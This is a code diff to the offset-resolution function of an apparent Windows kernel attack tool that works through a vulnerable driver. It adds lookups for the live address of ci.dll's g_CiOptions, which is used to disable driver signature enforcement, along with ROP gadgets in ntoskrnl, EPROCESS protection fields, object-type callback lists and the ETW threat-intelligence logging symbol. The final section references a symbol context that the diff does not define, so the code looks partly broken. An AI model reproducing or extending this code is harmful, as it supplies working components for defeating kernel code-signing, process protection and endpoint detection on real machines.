@@ -1,9 +1,14 @@
+
 #include "offsets.h"
 #include "global.h"
 #include <stdio.h>
 #include "NtoskrnlStructs.hpp"
 #include "GadgetEngine.h"
+#include "SymbolResolver.hpp"
 
+// ========================================================================
+// THE MACROS THAT WENT MISSING!
+// ========================================================================
 #define RESOLVE_FIELD(struct_name, field_name, target_var) \
     if (!ResolveField(struct_name, field_name, offsets.target_var)) { \
         printf("[!] Failed to resolve " struct_name "->" field_name "\n"); \
@@ -19,21 +24,20 @@
         return false; \
     }
 
-bool initoffset(VulnerableDriver &driver, kerneloffsets & offsets, bool rop) {
+
+bool initoffset(VulnerableDriver& driver, kerneloffsets& offsets, int other) {
     printf("[*] Initializing Dynamic Offset Engine...\n");
 
-
-    ImageMapping img{};
-    if (!MapImageFile(kDefaultNtosPath, img)) return false;
-
-
-
-    if (rop) {
+    if (other == 1) {
         printf("Initializating rop gadget finder...\n");
         if (offsets.GADGET_ret) {
             printf("already initialized.\n");
             return true;
         }
+
+        ImageMapping img{};
+        if (!MapImageFile(kDefaultNtosPath, img)) return false;
+
         auto GetGadget = [&](const std::string& query, ULONG64& target, bool needRet) {
             auto hits = FindGadgetByText(img, query, needRet);
             if (!hits.empty()) {
@@ -47,8 +51,56 @@ bool initoffset(VulnerableDriver &driver, kerneloffsets & offsets, bool rop) {
         GetGadget("pop rax ; ret", offsets.GADGET_pop_rax_ret, true);
         GetGadget("jmp rax", offsets.GADGET_jmp_rax, false);
         GetGadget("ret", offsets.GADGET_ret, false);
+
+        UnmapImageFile(img);
         return true;
     }
+
+    if (other == 0) {
+        if (offsets.g_CiOptions) {
+            printf("DSE already initialized.\n");
+            return true;
+        }
+
+        SymbolContext ctx{};
+
+        ctx.process = (HANDLE)0xBADBADBB; //stupid fake handle uhg this is annoying
+
+        SymSetOptions(SYMOPT_DEFERRED_LOADS | SYMOPT_UNDNAME);
+        SymInitializeW(ctx.process, L"srv*C:\\symbols*https://msdl.microsoft.com/download/symbols", FALSE);
+
+        printf("[*] Loading ci.dll into Symbol Engine...\n");
+        DWORD64 ciModuleBase = SymLoadModuleExW(ctx.process, nullptr, L"C:\\Windows\\System32\\ci.dll", nullptr, 0, 0, nullptr, 0);
+
+        if (ciModuleBase) {
+            if (auto sym = GetSymbolInfo(ctx, "g_CiOptions")) {
+                UINT64 ciLiveBase = getkrnlbase(driver, offsets, "ci.dll");
+                if (ciLiveBase) {
+                    offsets.g_CiOptions = ciLiveBase + sym->rva;
+                    printf("[+] g_CiOptions Live Address: 0x%llX\n", offsets.g_CiOptions);
+                }
+                else {
+                    printf("[-] Failed to find live base address of ci.dll in memory.\n");
+                }
+            }
+            else {
+                printf("[-] Failed to find g_CiOptions symbol in PDB.\n");
+            }
+            SymUnloadModule64(ctx.process, ciModuleBase);
+        }
+        else {
+            printf("[-] failed to load ci.dll into symbol engine.\n");
+        }
+
+        SymCleanup(ctx.process);
+        return true;
+    }
+
+    if (offsets.NTOSKRNLbase) {
+        printf("Main offsets already initialized.\n");
+        return true;
+    }
+
     ntstructs::NtoskrnlStructWalker w;
     w.Initialize();
 
@@ -61,8 +113,6 @@ bool initoffset(VulnerableDriver &driver, kerneloffsets & offsets, bool rop) {
         return false;
         };
 
-
-
     RESOLVE_FIELD("_EPROCESS", "ActiveProcessLinks", EP_ActiveProcessLinks);
     RESOLVE_FIELD("_EPROCESS", "UniqueProcessId", EP_UniqueProcessId);
     RESOLVE_FIELD("_EPROCESS", "ThreadListHead", EP_ThreadListHead);
@@ -73,9 +123,7 @@ bool initoffset(VulnerableDriver &driver, kerneloffsets & offsets, bool rop) {
     RESOLVE_FIELD("_EPROCESS", "Protection", EP_PS_PROTECTION);
     RESOLVE_FIELD("_EPROCESS", "SignatureLevel", EP_SignatureLevel);
     RESOLVE_FIELD("_KTHREAD", "SuspendCount", KT_SuspendCount);
-
-
-
+    RESOLVE_FIELD("_OBJECT_TYPE", "CallbackList", ObjectTypeCallbackList);
 
     RESOLVE_SYM("KiApcInterrupt", KiApcInterruptBase);
     RESOLVE_SYM("PsInitialSystemProcess", PsInitialSystemProcess);
@@ -92,23 +140,24 @@ bool initoffset(VulnerableDriver &driver, kerneloffsets & offsets, bool rop) {
     RESOLVE_SYM("KeBugCheckCallbackListHead", KeBugCheckCallbackListHead);
     RESOLVE_SYM("IopNotifyShutdownQueueHead", IopNotifyShutdownQueueHead);
     RESOLVE_SYM("EtwTiLogReadWriteVm", EtwTiLogReadWriteVm);
+    RESOLVE_SYM("PsProcessType", PsProcessType);
 
-
+    // syscall offsets
     HMODULE ntdll = GetModuleHandleA("ntdll.dll");
-    FARPROC stub = GetProcAddress(ntdll, "NtSetQuotaInformationFile");
-    uint32_t sysno = *(uint32_t*)((uint8_t*)stub + 4);
-    offsets.Syscall_NtSetQuotaInformationFile = sysno;
-    printf("[+] NtSetQuotaInformationFile Syscall Index: 0x%x\n", sysno);
+    if (ntdll) { // stupid stinking warning idc
+        FARPROC stub = GetProcAddress(ntdll, "NtSetQuotaInformationFile");
+        if (stub) {
+            uint32_t sysno = *(uint32_t*)((uint8_t*)stub + 4);
+            offsets.Syscall_NtSetQuotaInformationFile = sysno;
+            printf("[+] NtSetQuotaInformationFile Syscall Index: 0x%x\n", sysno);
+        }
+    }
 
-
+    // kernlbase 
     UINT64 ntso = getkrnlbase(driver, offsets, "ntoskrnl.exe");
     offsets.NTOSKRNLbase = ntso;
-    printf("[+] ntoskrnl base at: %llx", ntso);
+    printf("[+] ntoskrnl base at: 0x%llx\n", ntso);
 
-
-
-    // Cleanup
-    UnmapImageFile(img);
     SymCleanup(ctx.process);
 
     printf("\n[:0]= Everything dynamic and good !!! \n");
